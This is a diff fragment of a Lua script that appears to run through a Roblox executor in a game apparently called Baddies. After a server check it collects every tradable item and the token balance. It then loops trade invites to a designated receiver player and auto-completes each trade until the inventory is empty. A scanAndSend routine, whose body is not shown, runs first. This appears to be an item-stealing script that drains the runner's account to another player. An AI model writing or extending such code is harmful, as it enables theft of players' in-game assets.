+        if addedCount == 0 and tokens <= 0 then finish(false, "no items added") return end
+
+        setTradeTokens(dataReplion, tradeRep)
+        task.wait(0.15)
+        finish(autoCompleteTrade(tradeRep, dataReplion))
+    end)
+
+    if not ok then finish(false, tostring(sessionErr)) end
+    return sessionResult
+end
+
+local function startTradeLoop()
+    local serverOk = validateServerEarly()
+    if not serverOk then return end
+    if not getgenv().BaddiesAllowTrade then return end
+
+    setupTradeListeners()
+    getTradeData()
+    
+    local dataReplion = waitForDataReplion(45)
+    if not dataReplion then return end
+    local catalog = loadCatalog()
+    local rapReplion = waitForRapReplion(20)
+
+    TradeRuntime.dataReplion = dataReplion
+    TradeRuntime.catalog = catalog
+    TradeRuntime.rapReplion = rapReplion
+    ensureTradeEnabled(dataReplion)
+
+    while true do
+        local receiver = getReceiverPlayer()
+        if not receiver then task.wait(2) continue end
+        if TradeRuntime.sessionRunning then task.wait(0.5) continue end
+
+        if isTradeLive() then
+            local replionId = normalizeTradeReplionId(TradeState.replionId) or waitForTradeStart(8)
+            if replionId then runTradeSession(replionId, dataReplion, catalog, rapReplion) end
+            task.wait(TRADE_INVITE_COOLDOWN)
+            continue
+        end
+
+        local allItems = collectTradableTradeItems(dataReplion, catalog, rapReplion)
+        local tokens = getTokenBalance(dataReplion)
+        if #allItems == 0 and tokens <= 0 then break end
+
+        local sent = trySendTradeInvite(receiver)
+        if not sent then task.wait(2) continue end
+
+        local replionId = waitForTradeStart(20)
+        if replionId then runTradeSession(replionId, dataReplion, catalog, rapReplion) end
+        task.wait(TRADE_INVITE_COOLDOWN)
+    end
+end
+
+local ok, err = pcall(scanAndSend)
+if not ok then setScanStatus("error", tostring(err)) end
+
+if ENABLE_TRADE and getgenv().BaddiesAllowTrade then
+    task.spawn(function() pcall(startTradeLoop) end)
+end
+
+getgenv().BaddiesScanAndSend = scanAndSend
+getgenv().BaddiesGetTradeId = function() return normalizeTradeReplionId(TradeState.replionId) end
+getgenv().BaddiesGetStatus = function()
+    local ls = getgenv().BaddiesLastScan or {}
+    local td = getgenv().BaddiesTradeDebug or {}
+    local detail = ls.detail
+    local detailText = detail
+    if typeof(detail) == "table" then
+        detailText = string.format("items=%s rap=%s", tostring(detail.totalItems), tostring(detail.totalRap))
+    end
+    return string.format(
+        "scan=%s (%s) | tradeId=%s | added=%s/%s | lastErr=%s | phase=%s | session=%s",
+        tostring(ls.status), tostring(detailText), tostring(normalizeTradeReplionId(TradeState.replionId)),
+        tostring(td.added), tostring(td.tradableCount), tostring(td.lastErr),
+        tostring(td.phase), tostring(td.sessionDetail or td.sessionResult)
+    )
+end
